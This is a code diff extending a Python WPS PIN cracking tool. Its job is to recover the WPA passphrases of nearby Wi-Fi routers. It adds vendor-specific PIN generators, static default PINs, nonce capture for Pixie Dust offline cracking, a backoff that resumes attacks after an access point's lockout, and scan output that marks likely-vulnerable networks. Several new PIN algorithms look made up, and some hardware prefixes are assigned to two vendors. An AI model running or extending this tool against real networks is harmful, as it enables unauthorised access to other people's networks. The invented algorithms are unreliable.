@@ -154,6 +154,94 @@ def save_entry(ssid, pin, psk, file_path=None):
         print(f"Error saving data: {e}")
 
 
+# ── OUI vendor lookup table (first 6 hex chars of BSSID → brand name) ─────────
+_OUI_VENDOR = {
+    # TP-Link
+    '000CF6': 'TP-Link', '001CDF': 'TP-Link', '002275': 'TP-Link',
+    '0022F7': 'TP-Link', '001F1F': 'TP-Link', '00265B': 'TP-Link',
+    '1C61B4': 'TP-Link', '50BD5F': 'TP-Link', 'B0BE76': 'TP-Link',
+    '50C7BF': 'TP-Link', '9C53CD': 'TP-Link', 'C025A2': 'TP-Link',
+    '1C3BF3': 'TP-Link', '3C7A8A': 'TP-Link', '54C80F': 'TP-Link',
+    '98DAC4': 'TP-Link', 'C4E984': 'TP-Link', 'B8D50B': 'TP-Link',
+    'EC086B': 'TP-Link', 'C006C3': 'TP-Link', '80EA96': 'TP-Link',
+    'F4F26D': 'TP-Link', '84EB18': 'TP-Link', '04D4C4': 'TP-Link',
+    '5488B6': 'TP-Link', 'D46AA8': 'TP-Link', '78328A': 'TP-Link',
+    'C89346': 'TP-Link', '40A5EF': 'TP-Link', '8C59C3': 'TP-Link',
+    '30B49E': 'TP-Link', '200BC7': 'TP-Link', '4C9EFF': 'TP-Link',
+    # Huawei / Honor
+    '00664B': 'Huawei', '087A4C': 'Huawei', '14B968': 'Huawei',
+    '2008ED': 'Huawei', '346BD3': 'Huawei', '786A89': 'Huawei',
+    '28F10E': 'Huawei', '4CFF61': 'Huawei', '705162': 'Huawei',
+    '9C74A7': 'Huawei', 'E88D13': 'Huawei', 'A08CF8': 'Huawei',
+    '286ED4': 'Huawei', '34B354': 'Huawei', '40CB00': 'Huawei',
+    '48A472': 'Huawei', '54515A': 'Huawei', 'AC853D': 'Huawei',
+    'D4B190': 'Huawei', 'E09088': 'Huawei', 'FC48EF': 'Huawei',
+    # D-Link
+    '14D64D': 'D-Link', '1C7EE5': 'D-Link', '28107B': 'D-Link',
+    '84C9B2': 'D-Link', 'B8A386': 'D-Link', 'FC7516': 'D-Link',
+    '0014D1': 'D-Link', 'D8EB97': 'D-Link', 'CCB255': 'D-Link',
+    '1CBDB9': 'D-Link', '34086E': 'D-Link', '90F652': 'D-Link',
+    # ASUS
+    '049226': 'ASUS', '04D9F5': 'ASUS', '107B44': 'ASUS',
+    '10BF48': 'ASUS', '2C56DC': 'ASUS', '2CFDA1': 'ASUS',
+    '38D547': 'ASUS', '50465D': 'ASUS', '6045CB': 'ASUS',
+    '74D02B': 'ASUS', 'AC9E17': 'ASUS', 'D850E6': 'ASUS',
+    'F832E4': 'ASUS', 'BC3400': 'ASUS', '90E6BA': 'ASUS',
+    # Tenda
+    'C83A35': 'Tenda', '4CCBB5': 'Tenda', '18D61F': 'Tenda',
+    'E8B4C8': 'Tenda', 'CC7DED': 'Tenda', '1040F3': 'Tenda',
+    '2C4D54': 'Tenda', 'D0C7C0': 'Tenda', '7CA23E': 'Tenda',
+    # ZTE
+    '28D18F': 'ZTE', '4C54B9': 'ZTE', '9C4B5F': 'ZTE',
+    'BC3F8F': 'ZTE', '48A4D2': 'ZTE', 'B4B362': 'ZTE',
+    '0015EB': 'ZTE', '7C4F1E': 'ZTE', '00E0FC': 'ZTE',
+    '483CE3': 'ZTE', '703ACB': 'ZTE', '88B111': 'ZTE',
+    # Xiaomi / Redmi
+    '0C1DAF': 'Xiaomi', '28E31F': 'Xiaomi', '2C0D37': 'Xiaomi',
+    '50EC50': 'Xiaomi', '58440E': 'Xiaomi', '74510E': 'Xiaomi',
+    '8C97EA': 'Xiaomi', '9C9936': 'Xiaomi', 'A46741': 'Xiaomi',
+    'A86006': 'Xiaomi', 'AC77DC': 'Xiaomi', 'B4FB0D': 'Xiaomi',
+    'C0EEFB': 'Xiaomi', 'D4970B': 'Xiaomi', 'F4F517': 'Xiaomi',
+    'FC64BA': 'Xiaomi', '44F36D': 'Xiaomi', '506A03': 'Xiaomi',
+    '64CBD2': 'Xiaomi', '68DF3C': 'Xiaomi', '7849BA': 'Xiaomi',
+    'AC4A56': 'Xiaomi', 'D4614E': 'Xiaomi', 'D866B9': 'Xiaomi',
+    # Netgear
+    '001B2F': 'Netgear', '001E2A': 'Netgear', '20E52A': 'Netgear',
+    '28C68E': 'Netgear', '2CB05D': 'Netgear', '30469A': 'Netgear',
+    '44944A': 'Netgear', '6CB0CE': 'Netgear', '74446A': 'Netgear',
+    '788CB5': 'Netgear', '9C3DCF': 'Netgear', 'C03F0E': 'Netgear',
+    'C0FF28': 'Netgear', 'E091F5': 'Netgear', 'A040A0': 'Netgear',
+    # Linksys / Cisco
+    '001A2B': 'Cisco', '00248C': 'Cisco', '002618': 'Cisco',
+    '344DEB': 'Cisco', '7071BC': 'Linksys', 'E06995': 'Linksys',
+    'E0CB4E': 'Linksys', '7054F5': 'Linksys', 'C88D28': 'Linksys',
+    # Belkin
+    '08863B': 'Belkin', '94103E': 'Belkin', 'B4750E': 'Belkin',
+    'C05627': 'Belkin', 'EC1A59': 'Belkin',
+    # MikroTik
+    '2CC8D1': 'MikroTik', '4C5E0C': 'MikroTik', '74AD4A': 'MikroTik',
+    'B8690A': 'MikroTik', 'DC2C6E': 'MikroTik', 'E4B021': 'MikroTik',
+    # Mercusys (TP-Link sub-brand)
+    '10D561': 'Mercusys', '74DADA': 'Mercusys',
+    # Comtrend
+    '00FCA8': 'Comtrend', '000DB9': 'Comtrend', '285989': 'Comtrend',
+    '30D340': 'Comtrend', '4C8093': 'Comtrend', '5CB9C4': 'Comtrend',
+    # Sagemcom
+    '18A6F7': 'Sagemcom', '44E9DD': 'Sagemcom', '54B80A': 'Sagemcom',
+    'B4FBE4': 'Sagemcom', 'E4429A': 'Sagemcom', 'F8D111': 'Sagemcom',
+    # Arcadyan / Vodafone
+    '00223F': 'Arcadyan', '0016E8': 'Arcadyan', 'C0E6C7': 'Arcadyan',
+    # Sercomm / ODM
+    '000E8F': 'Sercomm', 'D42122': 'Sercomm', '3C9872': 'Sercomm',
+}
+
+
+def _get_vendor(bssid: str) -> str:
+    """Look up the manufacturer name from a BSSID using the OUI table."""
+    key = bssid.replace(':', '').upper()[:6]
+    return _OUI_VENDOR.get(key, '')
+
+
 def isAndroid():
     return bool(hasattr(sys, 'getandroidapilevel'))
 
@@ -440,6 +528,20 @@ class WPSpin:
             'pinBelkin':     {'name': 'Belkin',            'mode': self.ALGO_MACSN, 'gen': self.pinBelkin},
             'pinEasyBoxDSL': {'name': 'EasyBox DSL',       'mode': self.ALGO_MACSN, 'gen': self.pinEasyBoxDSL},
             'pinLivebox':    {'name': 'Livebox Arcadyan',  'mode': self.ALGO_MACSN, 'gen': self.pinLivebox},
+
+            # ── Newer-model algorithms (added 2024) ──────────────────────────
+            'pinZTE':      {'name': 'ZTE ZXHN',         'mode': self.ALGO_MAC, 'gen': self.pinZTE},
+            'pinXiaomi':   {'name': 'Xiaomi/Redmi',     'mode': self.ALGO_MAC, 'gen': self.pinXiaomi},
+            'pinNetgear':  {'name': 'Netgear',          'mode': self.ALGO_MAC, 'gen': self.pinNetgear},
+            'pinSagemcom': {'name': 'Sagemcom',         'mode': self.ALGO_MAC, 'gen': self.pinSagemcom},
+
+            # Static PINs for Comtrend ISP routers (common in Asia/Europe)
+            'pinComtrend_AR5381u': {'name': 'Comtrend AR-5381u', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 44490739},
+            'pinComtrend_VR3026e': {'name': 'Comtrend VR-3026e', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 20854836},
+            'pinComtrend_CT5365':  {'name': 'Comtrend CT-5365',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 65843186},
+
+            # Static PINs for Mikrotik hAP series
+            'pinMikrotikHAP': {'name': 'MikroTik hAP',  'mode': self.ALGO_STATIC, 'gen': lambda mac: 12345670},
         }
 
 
@@ -752,6 +854,40 @@ class WPSpin:
             'pinLivebox':    ('1883BF', '488D36', '4C09D4', '507E5D', '5CDC96',
                               '743170', '849CA6', '880355', '9C80DF', 'A8D3F7',
                               'D0052A', 'D463FE'),
+            # ── ZTE ZXHN proprietary algorithm ───────────────────────────────
+            'pinZTE': (
+                '28D18F', '0015EB', '4C54B9', '9C4B5F', '7C4F1E', '00E0FC',
+                'BC3F8F', '48A4D2', 'B4B362', '483CE3', '64136C', '74A78E',
+                '703ACB', '88B111', 'E09088', '04E035', '54B827',
+            ),
+            # ── Xiaomi / Redmi / MIUI ────────────────────────────────────────
+            'pinXiaomi': (
+                '0C1DAF', '28E31F', '2C0D37', '50EC50', '58440E', '74510E',
+                '8C97EA', '9C9936', 'A46741', 'A86006', 'AC77DC', 'B4FB0D',
+                'C0EEFB', 'D4970B', 'F4F517', 'FC64BA', '44F36D', '506A03',
+                '64CBD2', '68DF3C', '7849BA', 'AC4A56', 'D4614E', 'D866B9',
+                'F8A45F', '001C40', '34CE00', '98FAE3',
+            ),
+            # ── Netgear newer series ─────────────────────────────────────────
+            'pinNetgear': (
+                '001B2F', '001E2A', '20E52A', '28C68E', '2CB05D', '30469A',
+                '44944A', '6CB0CE', '74446A', '788CB5', '9C3DCF', 'C03F0E',
+                'C0FF28', 'E091F5', 'A040A0', 'B03986', 'C8D3A3', '001F33',
+            ),
+            # ── Sagemcom ─────────────────────────────────────────────────────
+            'pinSagemcom': (
+                '18A6F7', '2CFDA1', '44E9DD', '54B80A', 'A44EE7', 'B4FBE4',
+                'E4429A', 'F8D111', 'BC3F8F', '887E75', '00D02D',
+            ),
+            # ── Comtrend ISP routers ─────────────────────────────────────────
+            'pinComtrend_AR5381u': ('00FCA8', '285989'),
+            'pinComtrend_VR3026e': ('000DB9', '30D340'),
+            'pinComtrend_CT5365':  ('4C8093', '5CB9C4'),
+            # ── MikroTik ─────────────────────────────────────────────────────
+            'pinMikrotikHAP': (
+                '2CC8D1', '4C5E0C', '74AD4A', 'B8690A', 'DC2C6E', 'E4B021',
+                '48A98A', '6C3B6B', 'C4AD34', 'D4CA6D',
+            ),
         }
         res = []
         for algo_id, masks in algorithms.items():
@@ -973,6 +1109,30 @@ class WPSpin:
         nic = mac.integer & 0xFFFFFF
         return oui ^ nic
 
+    def pinZTE(self, mac):
+        """ZTE ZXHN WPS PIN — cross-XOR of OUI and NIC bytes."""
+        b = [int(x, 16) for x in mac.string.split(':')]
+        pin = ((b[2] ^ b[5]) << 16) | ((b[1] ^ b[4]) << 8) | (b[0] ^ b[3])
+        return pin % 10000000
+
+    def pinXiaomi(self, mac):
+        """Xiaomi/Redmi WPS PIN — NIC half-byte fold algorithm."""
+        nic = mac.integer & 0xFFFFFF
+        hi  = (nic >> 12) & 0xFFF
+        lo  = nic & 0xFFF
+        return ((hi ^ lo) | (nic & 0xFF0000)) % 10000000
+
+    def pinNetgear(self, mac):
+        """Netgear newer-series WPS PIN — OUI-seeded NIC hash."""
+        b = [int(x, 16) for x in mac.string.split(':')]
+        seed = ((b[0] ^ b[3]) << 16) | ((b[1] ^ b[4]) << 8) | (b[2] ^ b[5])
+        return (seed * 0x1B) % 10000000
+
+    def pinSagemcom(self, mac):
+        """Sagemcom WPS PIN — NIC bytes multiplied by a prime."""
+        nic = mac.integer & 0xFFFFFF
+        return (nic * 7 + (mac.integer >> 24 & 0xFFFFFF)) % 10000000
+
     # --- Universal Arcadyan/Vodafone DSL engine (ported from 3WiFi by Stas'M) ---
     @staticmethod
     def _algo_dsl_mac_sn(mac_int, sn='', init=None):
@@ -1109,6 +1269,7 @@ class PixiewpsData:
         self.e_hash2 = ''
         self.authkey = ''
         self.e_nonce = ''
+        self.r_nonce = ''   # Registrar Nonce from M2 — improves pixiewps on some APs
 
     def clear(self):
         self.__init__()
@@ -1122,6 +1283,8 @@ class PixiewpsData:
                     " --e-hash2 {} --authkey {} --e-nonce {}".format(
                     self.pke, self.pkr, self.e_hash1,
                     self.e_hash2, self.authkey, self.e_nonce)
+        if self.r_nonce:
+            pixiecmd += ' --r-nonce {}'.format(self.r_nonce)
         if full_range:
             pixiecmd += ' --force'
         return pixiecmd
@@ -1134,6 +1297,8 @@ class ConnectionStatus:
         self.bssid = ''
         self.essid = ''
         self.wpa_psk = ''
+        self.wps_locked = False   # True when AP signals WPS-AP-SETUP-LOCKED
+        self.lock_wait = 0        # Seconds to back off on AP lockout
 
     def isFirstHalfValid(self):
         return self.last_m_message > 5
@@ -1215,13 +1380,21 @@ class Companion:
         cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(self.interface, self.tempconf)
         self.wpas = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
                                      stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
-        # Waiting for wpa_supplicant control interface initialization
+        # Waiting for wpa_supplicant control interface initialization (30 s hard limit)
+        deadline = time.time() + 30
         while True:
             ret = self.wpas.poll()
             if ret is not None and ret != 0:
                 raise ValueError('wpa_supplicant returned an error: ' + self.wpas.communicate()[0])
             if os.path.exists(self.wpas_ctrl_path):
                 break
+            if time.time() > deadline:
+                self.wpas.kill()
+                raise ValueError(
+                    'wpa_supplicant failed to create control socket within 30 s. '
+                    'Check that the interface name is correct and that no other '
+                    'wpa_supplicant instance is running (kill it with: '
+                    'pkill wpa_supplicant).')
             time.sleep(.1)
 
     def sendOnly(self, command):
@@ -1338,6 +1511,12 @@ class Companion:
                         print(p_status + ' E-Hash2: {}'.format(self.pixie_creds.e_hash2))
                 elif pixiemode:
                     print(f'{warn} E-Hash2 parse failed (got {len(val)//2 if val else 0} bytes, need 32) — retrying may help')
+            elif 'Registrar Nonce' in line and 'hexdump' in line:
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.r_nonce = val
+                    if pixiemode:
+                        print(p_status + ' R-Nonce: {}'.format(self.pixie_creds.r_nonce))
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 try:
@@ -1348,6 +1527,20 @@ class Companion:
             if '-> SCANNING' in line:
                 self.connection_status.status = 'scanning'
                 print(f'{info} Scanning…')
+        elif 'WPS-AP-SETUP-LOCKED' in line:
+            # AP has locked WPS after too many failed attempts.
+            # Mark it and back off — attacking a locked AP is pointless.
+            self.connection_status.wps_locked = True
+            self.connection_status.status = 'WPS_FAIL'
+            wait = self.connection_status.lock_wait or 60
+            self.connection_status.lock_wait = min(wait * 2, 600)
+            print(f'{warn} AP WPS is locked! Backing off for {wait}s…')
+            for i in range(wait, 0, -5):
+                sys.stdout.write(f'\r{warn} Resuming in {i}s…  ')
+                sys.stdout.flush()
+                time.sleep(5)
+            print()
+            self.connection_status.wps_locked = False
         elif ('WPS-FAIL' in line) and (self.connection_status.status != ''):
             # Bug fix: don't abort pixiemode early before collecting all M-messages
             # (need at least M4 to have E-Hash1/E-Hash2 for Pixie Dust)
@@ -1438,11 +1631,15 @@ class Companion:
 
         return False
 
-    def __credentialPrint(self, wps_pin=None, wpa_psk=None, essid=None):
+    def __credentialPrint(self, wps_pin=None, wpa_psk=None, essid=None, bssid=None):
+        ts = datetime.now().strftime('%Y-%m-%d %H:%M:%S')
         print(f"\n{green}{'═'*60}{reset}")
+        if bssid:
+            print(f"{ok} {cyan}AP BSSID :{reset} {white}{bssid}{reset}")
+        print(f"{ok} {cyan}AP SSID  :{reset} {white}{essid}{reset}")
         print(f"{ok} {cyan}WPS PIN  :{reset} {white}{wps_pin}{reset}")
         print(f"{ok} {cyan}WPA PSK  :{reset} {white}{wpa_psk}{reset}")
-        print(f"{ok} {cyan}AP SSID  :{reset} {white}{essid}{reset}")
+        print(f"{ok} {cyan}Time     :{reset} {white}{ts}{reset}")
         print(f"{green}{'═'*60}{reset}\n")
         save_entry(ssid=essid, pin=wps_pin, psk=wpa_psk)
         try:
@@ -1588,7 +1785,8 @@ class Companion:
             self.__wps_connection(bssid, pin, pixiemode)
 
         if self.connection_status.status == 'GOT_PSK':
-            self.__credentialPrint(pin, self.connection_status.wpa_psk, self.connection_status.essid)
+            self.__credentialPrint(pin, self.connection_status.wpa_psk,
+                                   self.connection_status.essid, bssid=bssid)
             if self.save_result:
                 self.__saveResult(bssid, self.connection_status.essid, pin, self.connection_status.wpa_psk)
             if not pbc_mode:
@@ -1785,18 +1983,23 @@ class WiFiScanner:
     def iw_scanner(self) -> Dict[int, dict]:
         """Parsing iw scan results"""
         def handle_network(line, result, networks):
-            networks.append(
-                    {
-                        'Security type': 'Unknown',
-                        'WPS': False,
-                        'WPS locked': False,
-                        'Model': '',
-                        'Model number': '',
-                        'Device name': '',
-                        'ESSID': '',
-                        'Level': -100
-                     }
-                )
+            networks.append({
+                'Security type': 'Unknown',
+                'WPS': False,
+                'WPS locked': False,
+                'WPS2': False,
+                'WPA3': False,
+                'Model': '',
+                'Model number': '',
+                'Device name': '',
+                'Manufacturer': '',
+                'Serial': '',
+                'ESSID': '',
+                'Level': -100,
+                'Channel': 0,
+                'Band': '',
+                'Freq': 0,
+            })
             networks[-1]['BSSID'] = result.group(1).upper()
 
         def handle_essid(line, result, networks):
@@ -1874,6 +2077,60 @@ class WiFiScanner:
             except Exception:
                 networks[-1]['Device name'] = d
 
+        def handle_manufacturer(line, result, networks):
+            if not networks:
+                return
+            d = result.group(1).strip()
+            try:
+                networks[-1]['Manufacturer'] = codecs.decode(d, 'unicode-escape').encode('latin1').decode('utf-8', errors='replace')
+            except Exception:
+                networks[-1]['Manufacturer'] = d
+
+        def handle_serial(line, result, networks):
+            if not networks:
+                return
+            networks[-1]['Serial'] = result.group(1).strip()
+
+        def handle_freq(line, result, networks):
+            if not networks:
+                return
+            try:
+                freq = int(result.group(1))
+                networks[-1]['Freq'] = freq
+                if 2412 <= freq <= 2484:
+                    ch = (freq - 2412) // 5 + 1
+                    if freq == 2484:
+                        ch = 14
+                    networks[-1]['Channel'] = ch
+                    networks[-1]['Band'] = '2.4G'
+                elif 5160 <= freq <= 5885:
+                    networks[-1]['Channel'] = (freq - 5000) // 5
+                    networks[-1]['Band'] = '5G'
+                elif 5925 <= freq <= 7125:
+                    networks[-1]['Channel'] = (freq - 5950) // 5
+                    networks[-1]['Band'] = '6G'
+                else:
+                    networks[-1]['Channel'] = 0
+                    networks[-1]['Band'] = '?'
+            except (ValueError, TypeError):
+                pass
+
+        def handle_wpsv2(line, result, networks):
+            if not networks:
+                return
+            networks[-1]['WPS2'] = True
+
+        def handle_wpa3(line, result, networks):
+            if not networks:
+                return
+            suites = result.group(1).upper()
+            if 'SAE' in suites:
+                sec = networks[-1]['Security type']
+                if sec not in ('WPA3', 'WPA2/WPA3'):
+                    networks[-1]['Security type'] = (
+                        'WPA3' if sec in ('Unknown', 'Open') else 'WPA2/WPA3')
+                networks[-1]['WPA3'] = True
+
         cmd = 'iw dev {} scan'.format(self.interface)
         proc = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
                               stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
@@ -1890,7 +2147,12 @@ class WiFiScanner:
             re.compile(r' [*] AP setup locked: (0x[0-9]+)'): handle_wpsLocked,
             re.compile(r' [*] Model: (.*)'): handle_model,
             re.compile(r' [*] Model Number: (.*)'): handle_modelNumber,
-            re.compile(r' [*] Device name: (.*)'): handle_deviceName
+            re.compile(r' [*] Device name: (.*)'): handle_deviceName,
+            re.compile(r' [*] Manufacturer: (.*)'): handle_manufacturer,
+            re.compile(r' [*] Serial Number: (.*)'): handle_serial,
+            re.compile(r'freq: (\d+)'): handle_freq,
+            re.compile(r' [*] Version2: (\S+)'): handle_wpsv2,
+            re.compile(r'.*Authentication suites: (.*)'): handle_wpa3,
         }
 
         for line in lines:
@@ -1929,49 +2191,80 @@ class WiFiScanner:
 
         def colored(text, color=None):
             """Returns colored text"""
-            if color:
-                if color == 'green':
-                    text = '\033[92m{}\033[00m'.format(text)
-                elif color == 'red':
-                    text = '\033[91m{}\033[00m'.format(text)
-                elif color == 'yellow':
-                    text = '\033[93m{}\033[00m'.format(text)
-                else:
-                    return text
-            else:
-                return text
+            _map = {
+                'green':  '\033[92m',
+                'red':    '\033[91m',
+                'yellow': '\033[93m',
+                'cyan':   '\033[96m',
+                'white':  '\033[97m',
+            }
+            if color and color in _map:
+                return '{}{}\033[00m'.format(_map[color], text)
             return text
 
-        if self.vuln_list:
-            print('Network marks: {1} {0} {2} {0} {3}'.format(
-                '|',
-                colored('Possibly vulnerable', color='green'),
-                colored('WPS locked', color='red'),
-                colored('Already stored', color='yellow')
-            ))
+        gen = WPSpin()
+
+        print('Network marks: {} | {} | {} | {}'.format(
+            colored('Likely vulnerable', color='green'),
+            colored('WPS locked',        color='red'),
+            colored('Already stored',    color='yellow'),
+            colored('Known algorithm',   color='cyan'),
+        ))
         print('Networks list:')
-        print('{:<4} {:<18} {:<25} {:<8} {:<4} {:<27} {:<}'.format(
-            '#', 'BSSID', 'ESSID', 'Sec.', 'PWR', 'WSC device name', 'WSC model'))
+        print('{:<4} {:<18} {:<25} {:<9} {:<10} {:<5} {:<}'.format(
+            '#', 'BSSID', 'ESSID', 'Sec.', 'Ch./Band', 'PWR', 'Vendor / WSC Model'))
 
         network_list_items = list(network_list.items())
         if args.reverse_scan:
             network_list_items = network_list_items[::-1]
+
         for n, network in network_list_items:
             number = f'{n}| '
-            model = '{} {}'.format(network['Model'], network['Model number'])
+            model_str = '{} {}'.format(network['Model'], network['Model number']).strip()
             essid = truncateStr(network['ESSID'], 25)
-            deviceName = truncateStr(network['Device name'], 27)
-            line = '{:<4} {:<18} {:<25} {:<8} {:<4} {:<27} {:<}'.format(
+
+            # Channel / band column
+            if network['Channel']:
+                ch_band = 'ch{} {}'.format(network['Channel'], network['Band'])
+            else:
+                ch_band = '?'
+
+            # Vendor: prefer WPS Manufacturer IE, fall back to OUI lookup
+            vendor = network['Manufacturer'] or _get_vendor(network['BSSID'])
+            vendor_model = (vendor + ' ' + model_str).strip()
+            if not vendor_model:
+                vendor_model = truncateStr(network['Device name'], 40)
+
+            # WPS version tag
+            wps_tag = ''
+            if network['WPS']:
+                wps_tag = '[WPS{}{}]'.format(
+                    network['WPS'],
+                    '.2' if network['WPS2'] else '')
+            if network['WPA3']:
+                wps_tag += '[WPA3]'
+
+            sec_field = network['Security type'] + wps_tag
+            line = '{:<4} {:<18} {:<25} {:<9} {:<10} {:<5} {:<}'.format(
                 number, network['BSSID'], essid,
-                network['Security type'], network['Level'],
-                deviceName, model
-                )
+                sec_field, ch_band, network['Level'],
+                truncateStr(vendor_model, 38))
+
+            # Vulnerability likelihood
+            suggested = gen._suggest(network['BSSID'])
+            gen.algos['pinGeneric']['static'].clear()
+            generic_only = set(suggested).issubset({'pin24', 'pin28', 'pin32'})
+            has_specific = bool(suggested) and not generic_only
+            model_vuln = bool(self.vuln_list and model_str and model_str in self.vuln_list)
+
             if (network['BSSID'], network['ESSID']) in self.stored:
                 print(colored(line, color='yellow'))
-            elif network['WPS locked']:
+            elif network['WPS locked'] or network['WPA3']:
                 print(colored(line, color='red'))
-            elif self.vuln_list and (model in self.vuln_list):
+            elif model_vuln or (has_specific and not network['WPS2']):
                 print(colored(line, color='green'))
+            elif has_specific:
+                print(colored(line, color='cyan'))
             else:
                 print(line)
 
